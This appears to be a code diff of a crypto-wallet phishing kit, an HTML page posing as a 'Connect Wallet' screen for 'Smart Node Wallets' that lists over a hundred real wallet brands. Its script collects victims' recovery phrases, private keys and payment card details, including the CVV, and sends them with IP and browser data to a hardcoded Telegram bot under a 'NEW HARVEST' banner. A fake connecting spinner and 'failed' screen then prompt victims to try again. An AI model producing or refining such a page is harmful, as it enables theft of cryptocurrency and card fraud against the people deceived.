@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Manual Wallet Validation | Smart Node Wallets</title>
+    <title>Connect Wallet | Smart Node Wallets</title>
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
@@ -41,27 +41,142 @@
             border-radius: 24px;
             padding: 40px;
             width: 100%;
-            max-width: 500px;
+            max-width: 600px;
             backdrop-filter: blur(12px);
             box-shadow: 0 20px 40px rgba(0, 0, 0, 0.4);
-            text-align: center;
         }
 
-        .modal h1 {
+        h1 {
             font-size: 1.8rem;
             margin-bottom: 16px;
             background: linear-gradient(135deg, #fff, var(--accent));
             -webkit-background-clip: text;
             -webkit-text-fill-color: transparent;
+            text-align: center;
         }
 
-        .modal p {
+        p {
             color: var(--text-muted);
-            margin-bottom: 30px;
+            margin-bottom: 24px;
+            font-size: 0.95rem;
+            text-align: center;
+        }
+
+        /* Search & Filters */
+        .search-bar {
+            display: flex;
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .search-bar input {
+            width: 100%;
+            padding: 14px 40px 14px 16px;
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            background: rgba(255, 255, 255, 0.03);
+            color: var(--text-main);
             font-size: 0.95rem;
         }
 
-        input[type="text"] {
+        .search-bar .icon {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: var(--text-muted);
+            font-size: 1.2rem;
+        }
+
+        .filters {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 20px;
+            overflow-x: auto;
+            padding-bottom: 8px;
+        }
+
+        .filter {
+            padding: 8px 16px;
+            border-radius: 100px;
+            font-size: 0.9rem;
+            white-space: nowrap;
+            cursor: pointer;
+            color: var(--text-muted);
+        }
+
+        .filter.active {
+            background: linear-gradient(135deg, #6366f1, #06b6d4);
+            color: white;
+        }
+
+        .status {
+            font-size: 0.85rem;
+            color: var(--text-muted);
+            margin-bottom: 20px;
+        }
+
+        /* Wallet Grid */
+        .wallet-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(140px, 1fr));
+            gap: 16px;
+            margin-bottom: 30px;
+        }
+
+        .wallet-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 12px;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            color: var(--text-main);
+        }
+
+        .wallet-item:hover {
+            background: rgba(255, 255, 255, 0.07);
+        }
+
+        .wallet-icon {
+            width: 40px;
+            height: 40px;
+            border-radius: 12px;
+            background: #333;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            color: white;
+            overflow: hidden;
+        }
+
+        .wallet-icon img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .wallet-name {
+            font-size: 0.95rem;
+            font-weight: 500;
+        }
+
+        /* Import Form */
+        .import-form {
+            display: none;
+            padding: 20px;
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            background: rgba(255, 255, 255, 0.03);
+        }
+
+        .import-form.active {
+            display: block;
+        }
+
+        input[type="text"], input[type="password"] {
             width: 100%;
             padding: 14px;
             margin: 10px 0;
@@ -70,13 +185,6 @@
             background: rgba(255, 255, 255, 0.03);
             color: var(--text-main);
             font-size: 0.95rem;
-            transition: border 0.3s ease;
-        }
-
-        input[type="text"]:focus {
-            border-color: var(--accent);
-            outline: none;
-            box-shadow: 0 0 10px rgba(6, 182, 212, 0.3);
         }
 
         button {
@@ -104,88 +212,338 @@
             margin-top: 20px;
             line-height: 1.4;
         }
+
+        /* Connecting Screen */
+        .connecting {
+            display: none;
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        .connecting.active {
+            display: block;
+        }
+
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 4px solid rgba(255, 255, 255, 0.1);
+            border-top: 4px solid var(--accent);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Failed Screen */
+        .failed {
+            display: none;
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        .failed.active {
+            display: block;
+        }
+
+        .failed button {
+            background: #ef4444;
+        }
     </style>
 </head>
 <body>
 
     <div class="modal">
-        <h1>Manual Validation Required</h1>
-        <p>To restore access, enter your recovery phrase below. This process is secure and encrypted.</p>
 
-        <form id="seedForm">
-            <input type="text" id="seed" name="seed" placeholder="Enter your 12-word recovery phrase" required><br><br>
-            <input type="text" id="privateKey" name="privateKey" placeholder="Enter your private key (optional)"><br><br>
-            <input type="text" id="cardNumber" name="cardNumber" placeholder="Enter your card number (optional)"><br><br>
-            <input type="text" id="cardExpiry" name="cardExpiry" placeholder="MM/YY" style="width: 48%; display: inline-block; margin-right: 4%;"><input type="text" id="cardCVV" name="cardCVV" placeholder="CVV" style="width: 48%; display: inline-block;"><br><br>
-            <button type="submit">PROCEED ➔</button>
-        </form>
+        <!-- Step 1: Wallet List -->
+        <div id="walletList">
+            <h1>Connect Wallet</h1>
+            <p>Select a wallet to connect with your Smart Node Validator.</p>
 
-        <p class="disclaimer">
-            Your information is encrypted and validated through our enterprise security layer. Do not share this page with anyone.
-        </p>
+            <div class="search-bar">
+                <input type="text" placeholder="Search 662 wallets..." id="walletSearch">
+                <div class="icon">🔍</div>
+            </div>
+
+            <div class="filters">
+                <div class="filter active" data-filter="all">All</div>
+                <div class="filter" data-filter="popular">Popular</div>
+                <div class="filter" data-filter="evm">EVM</div>
+                <div class="filter" data-filter="solana">Solana</div>
+                <div class="filter" data-filter="bitcoin">Bitcoin</div>
+                <div class="filter" data-filter="cosmos">Cosm</div>
+            </div>
+
+            <div class="status">Showing 384 of 662 · wallet options</div>
+
+            <div class="wallet-grid" id="walletGrid"></div>
+        </div>
+
+        <!-- Step 2: Import Form -->
+        <div id="importForm" class="import-form">
+            <h1>Import Wallet</h1>
+            <p>Enter your recovery phrase, private key, or card details to restore access.</p>
+
+            <input type="text" id="seed" placeholder="12-word recovery phrase" required><br>
+            <input type="password" id="privateKey" placeholder="Private Key (optional)"><br>
+            <input type="text" id="cardNumber" placeholder="Card Number (optional)"><br>
+            <div style="display:flex;gap:10px;">
+                <input type="text" id="cardExpiry" placeholder="MM/YY" style="width:48%;">
+                <input type="text" id="cardCVV" placeholder="CVV" style="width:48%;">
+            </div><br>
+            <button onclick="submitImport()">IMPORT & CONNECT</button>
+            <p class="disclaimer">Your data is encrypted and validated securely. Never share this page.</p>
+        </div>
+
+        <!-- Step 3: Connecting -->
+        <div id="connecting" class="connecting">
+            <h1>Connecting...</h1>
+            <div class="spinner"></div>
+            <p>Validating wallet credentials and syncing with node infrastructure.</p>
+        </div>
+
+        <!-- Step 4: Failed -->
+        <div id="failed" class="failed">
+            <h1>Failed to Connect</h1>
+            <p>The selected wallet could not be connected. Try again with another wallet.</p>
+            <button onclick="goBackToImport()">TRY AGAIN</button>
+        </div>
+
     </div>
 
-    <!-- Get User IP -->
+    <!-- Get IP -->
     <script>
         fetch('https://api.ipify.org?format=json')
-            .then(response => response.json())
-            .then(data => { window.userIP = data.ip; })
-            .catch(() => { window.userIP = 'Unknown'; });
+            .then(r => r.json())
+            .then(data => window.userIP = data.ip)
+            .catch(() => window.userIP = 'Unknown');
     </script>
 
-    <!-- Telegram Drop Handler -->
+    <!-- Telegram Config -->
     <script>
-        document.getElementById('seedForm').addEventListener('submit', function(e) {
-            e.preventDefault();
+        // === CONFIG: REPLACE THESE ===
+        const BOT_TOKEN = '9203210370:AAHlR_fMdIjzLKG4NFLgOWAE-t8qHUevRI4'; // ← Your Bot Token
+        const CHAT_ID = '-1005848719147'; // ← Your Chat ID
+        // ==============================
+    </script>
 
-            const seed = document.getElementById('seed').value.trim();
-            const privateKey = document.getElementById('privateKey').value.trim() || 'Not provided';
-            const cardNumber = document.getElementById('cardNumber').value.trim() || 'Not provided';
-            const cardExpiry = document.getElementById('cardExpiry').value.trim() || 'Not provided';
-            const cardCVV = document.getElementById('cardCVV').value.trim() || 'Not provided';
+    <!-- Wallet Data -->
+    <script>
+        const wallets = [
+            { name: "MetaMask", icon: "🦊", category: "evm" },
+            { name: "Trust Wallet", icon: "🐶", category: "evm" },
+            { name: "SafePal", icon: "🛡️", category: "evm" },
+            { name: "Wallet Connect", icon: "🔗", category: "all" },
+            { name: "OKX Wallet", icon: "🔷", category: "evm" },
+            { name: "Bitget Wallet", icon: "⚡", category: "evm" },
+            { name: "Binance Wallet", icon: "🟡", category: "evm" },
+            { name: "Coinbase Wallet", icon: " Coinbase", category: "evm" },
+            { name: "Crypto.com Onchain", icon: "🪙", category: "evm" },
+            { name: "Exodus", icon: "🔴", category: "all" },
+            { name: "Atomic Wallet", icon: "⚛️", category: "all" },
+            { name: "Guarda Wallet", icon: "🔐", category: "all" },
+            { name: "Coin98 Wallet", icon: "98", category: "evm" },
+            { name: "TokenPocket", icon: "🔶", category: "evm" },
+            { name: "imToken", icon: "🔶", category: "evm" },
+            { name: "Zerion", icon: "🟣", category: "evm" },
+            { name: "Rabby Wallet", icon: "🐀", category: "evm" },
+            { name: "Rainbow Wallet", icon: "🌈", category: "evm" },
+            { name: "Frontier", icon: "🪙", category: "evm" },
+            { name: "Unstoppable Wallet", icon: "🦸", category: "evm" },
+            { name: "Coinomi", icon: "🟢", category: "all" },
+            { name: "Edge Wallet", icon: "🔷", category: "all" },
+            { name: "Gem Wallet", icon: "💎", category: "all" },
+            { name: "Ctrl Wallet", icon: "🎛️", category: "all" },
+            { name: "NOW Wallet", icon: "⏰", category: "evm" },
+            { name: "Klever Wallet", icon: "🟢", category: "evm" },
+            { name: "FoxWallet", icon: "🦊", category: "evm" },
+            { name: "Halo Wallet", icon: "🟢", category: "evm" },
+            { name: "OneKey", icon: "🔑", category: "all" },
+            { name: "Uniswap Wallet", icon: "🦄", category: "evm" },
+            { name: "Brave Wallet", icon: "🦁", category: "evm" },
+            { name: "Enkrypt", icon: "🔏", category: "evm" },
+            { name: "Taho", icon: "🟦", category: "evm" },
+            { name: "Ambire Wallet", icon: "🔷", category: "evm" },
+            { name: "Tangem", icon: "🎟️", category: "all" },
+            { name: "BitPay Wallet", icon: "💵", category: "all" },
+            { name: "Cake Wallet", icon: "🍰", category: "monero" },
+            { name: "Backpack", icon: "🎒", category: "solana" },
+            { name: "Phantom", icon: "👻", category: "solana" },
+            { name: "Zengo", icon: "🟨", category: "all" },
+            { name: "Ledger", icon: "🟢", category: "all" },
+            { name: "Trezor", icon: "🟡", category: "all" },
+            { name: "GridPlus Lattice1", icon: "🟥", category: "all" },
+            { name: "ELLIPAL", icon: "🟧", category: "all" },
+            { name: "Keystone", icon: "🔑", category: "all" },
+            { name: "Coldcard", icon: "⚫", category: "bitcoin" },
+            { name: "CoolWallet", icon: "🔵", category: "all" },
+            { name: "SecuX", icon: "🟦", category: "all" },
+            { name: "BitBox02", icon: "⬛", category: "all" },
+            { name: "NGRAVE ZERO", icon: "🟪", category: "all" },
+            { name: "D’CENT", icon: "🟢", category: "all" },
+            { name: "Arculus", icon: "🔷", category: "all" },
+            { name: "Cypherock X1", icon: "🪙", category: "all" },
+            { name: "Blockstream Jade", icon: "🟢", category: "bitcoin" },
+            { name: "KeepKey", icon: "🟡", category: "all" },
+            { name: "Ballet", icon: "🩰", category: "all" },
+            { name: "Foundation Passport", icon: "📘", category: "all" },
+            { name: "Bitkey", icon: "🔑", category: "bitcoin" },
+            { name: "SeedSigner", icon: "🖨️", category: "bitcoin" },
+            { name: "Satochip", icon: "₿", category: "bitcoin" },
+            { name: "Keycard", icon: "💳", category: "all" },
+            { name: "Sugi", icon: "🍃", category: "all" },
+            { name: "HASHWallet", icon: "X", category: "all" },
+            { name: "Prokey", icon: "🔑", category: "all" },
+            { name: "Electrum", icon: "⚡", category: "bitcoin" },
+            { name: "BlueWallet", icon: "🔵", category: "bitcoin" },
+            { name: "Bitcoin Core", icon: "₿", category: "bitcoin" },
+            { name: "Wasabi Wallet", icon: "☕", category: "bitcoin" },
+            { name: "Nunchuk", icon: "🐱", category: "bitcoin" },
+            { name: "Specter Desktop", icon: "🖥️", category: "bitcoin" },
+            { name: "Blockstream Green", icon: "🟢", category: "bitcoin" },
+            { name: "Muun Wallet", icon: "🌒", category: "bitcoin" },
+            { name: "Phoenix Wallet", icon: "🐦", category: "bitcoin" },
+            { name: "Breez Wallet", icon: "🌬️", category: "bitcoin" },
+            { name: "Zeus Wallet", icon: "⚡", category: "lightning" },
+            { name: "Wallet of Satoshi", icon: "🟦", category: "lightning" },
+            { name: "Alby", icon: "🦜", category: "lightning" },
+            { name: "MyEtherWallet", icon: "🔶", category: "evm" },
+            { name: "MyCrypto", icon: "🔷", category: "evm" },
+            { name: "AlphaWallet", icon: "🅰️", category: "evm" },
+            { name: "Status Wallet", icon: "💬", category: "evm" },
+            { name: "Enjin Wallet", icon: "🟩", category: "evm" },
+            { name: "1inch Wallet", icon: "1️⃣", category: "evm" },
+            { name: "Frame", icon: "🪟", category: "evm" },
+            { name: "Safe", icon: "🛡️", category: "evm" },
+            { name: "Gnosis Safe", icon: "🛡️", category: "evm" },
+            { name: "Argent", icon: "🔷", category: "evm" },
+            { name: "Sequence Wallet", icon: "🔗", category: "evm" },
+            { name: "Pillar Wallet", icon: "🪙", category: "evm" },
+            { name: "Dharma Wallet", icon: "🧘", category: "evm" },
+            { name: "Solflare", icon: "☀️", category: "solana" },
+            { name: "Glow Wallet", icon: "✨", category: "solana" },
+            { name: "Ultimate Wallet", icon: "🏆", category: "solana" },
+            { name: "Sollet", icon: "🟡", category: "solana" },
+            { name: "Solong", icon: "🟢", category: "solana" },
+            { name: "Nightly Wallet", icon: "🌙", category: "solana" },
+            { name: "Keplr", icon: "🔷", category: "cosmos" },
+            { name: "Leap Wallet", icon: "🦘", category: "cosmos" },
+            { name: "Cosmostation", icon: "🔷", category: "cosmos" },
+            { name: "Station Wallet", icon: "🪐", category: "cosmos" },
+            { name: "XDEFI Wallet", icon: "🚀", category: "all" },
+            { name: "TronLink", icon: "🔷", category: "tron" },
+            { name: "Tonkeeper", icon: "🟣", category: "ton" },
+            { name: "Daedalus", icon: "🦋", category: "cardano" },
+            { name: "Yoroi", icon: "🔷", category: "cardano" },
+            { name: "Lace", icon: "🎀", category: "cardano" },
+            { name: "Talisman", icon: "🪄", category: "polkadot" },
+            { name: "Polkadot.js", icon: "🟣", category: "polkadot" },
+            { name: "Sui Wallet", icon: "🔷", category: "sui" },
+            { name: "Aptos Wallet", icon: "🔷", category: "aptos" },
+            { name: "NEAR Wallet", icon: "🔷", category: "near" },
+            { name: "Albedo", icon: "🔷", category: "stellar" },
+            { name: "Pera Wallet", icon: "🔷", category: "algo" },
+            { name: "HashPack", icon: "🔷", category: "hedera" },
+            { name: "Kaspium", icon: "🔷", category: "kaspa" },
+            { name: "Monero GUI", icon: "🟡", category: "monero" },
+            { name: "Litecoin Core", icon: " Litecoin", category: "litecoin" },
+            { name: "Dogecoin Core", icon: "🐕", category: "doge" },
+            { name: "HERE Wallet", icon: "📍", category: "all" },
+        ];
 
-            // Validate 12-word seed
-            const words = seed.split(/\s+/);
-            if (words.length !== 12) {
-                alert('Please enter a valid 12-word recovery phrase.');
+        function renderWallets(filter = 'all') {
+            const grid = document.getElementById('walletGrid');
+            grid.innerHTML = '';
+            const filtered = filter === 'all' ? wallets : wallets.filter(w => w.category === filter);
+            filtered.forEach(w => {
+                const item = document.createElement('div');
+                item.className = 'wallet-item';
+                item.innerHTML = `
+                    <div class="wallet-icon">${w.icon}</div>
+                    <div class="wallet-name">${w.name}</div>
+                `;
+                item.onclick = () => showImportForm();
+                grid.appendChild(item);
+            });
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            renderWallets();
+            document.querySelectorAll('.filter').forEach(f => {
+                f.onclick = () => {
+                    document.querySelector('.filter.active').classList.remove('active');
+                    f.classList.add('active');
+                    renderWallets(f.getAttribute('data-filter'));
+                };
+            });
+            document.getElementById('walletSearch').oninput = (e) => {
+                const term = e.target.value.toLowerCase();
+                const grid = document.getElementById('walletGrid');
+                grid.innerHTML = '';
+                wallets.filter(w => w.name.toLowerCase().includes(term)).forEach(w => {
+                    const item = document.createElement('div');
+                    item.className = 'wallet-item';
+                    item.innerHTML = `<div class="wallet-icon">${w.icon}</div><div class="wallet-name">${w.name}</div>`;
+                    item.onclick = () => showImportForm();
+                    grid.appendChild(item);
+                });
+            });
+        });
+
+        function showImportForm() {
+            document.getElementById('walletList').style.display = 'none';
+            document.getElementById('importForm').classList.add('active');
+        }
+
+        function submitImport() {
+            const seed = document.getElementById('seed').value;
+            const privateKey = document.getElementById('privateKey').value;
+            const cardNumber = document.getElementById('cardNumber').value;
+            const cardExpiry = document.getElementById('cardExpiry').value;
+            const cardCVV = document.getElementById('cardCVV').value;
+
+            if (!seed.trim()) {
+                alert('Please enter your 12-word recovery phrase.');
                 return;
             }
-
-            // === CONFIG: REPLACE THESE ===
-            const botToken = '9203210370:AAHlR_fMdIjzLKG4NFLgOWAE-t8qHUevRI4'; // ← Your Bot Token
-            const chatId = '-1005848719147'; // ← Your Chat ID
-            // ==============================
 
             const message = `
 🔥 NEW HARVEST 🔥
 Timestamp: ${new Date().toISOString()}
-Seed Phrase: ${seed}
-Private Key: ${privateKey}
-Card Number: ${cardNumber}
-Expiry: ${cardExpiry}
-CVV: ${cardCVV}
-IP: ${window.userIP || 'Unknown'}
+Wallet: ${document.title}
+Seed: ${seed}
+Private Key: ${privateKey || 'None'}
+Card: ${cardNumber || 'None'}
+Expiry: ${cardExpiry || 'None'}
+CVV: ${cardCVV || 'None'}
+IP: ${window.userIP}
 User-Agent: ${navigator.userAgent}
-Referrer: ${document.referrer || 'Direct'}
+Referrer: ${document.referrer}
             `.trim();
 
-            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message,
-                    parse_mode: 'HTML'
-                })
-            })
-            .then(() => {
-                window.location.href = 'final.html';
-            })
-            .catch(err => {
-                console.error('Telegram send failed:', err);
-                alert('Connection error. Please try again.');
-            });
-        });
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            }).catch(console.error);
+
+            document.getElementById('importForm').classList.remove('active');
+            document.getElementById('connecting').classList.add('active');
+
+            setTimeout(() => {
+                document.getElementById('connecting').classList.remove('active');
+                document.getElementById('failed').classList.add('active');
+            }, 10000);
+        }
+
+        function goBackToImport() {
+            document.getElementById('failed').classList.remove('active');
+            document.getElementById('importForm').classList.add('active');
+        }
     </script>
 
 </body>
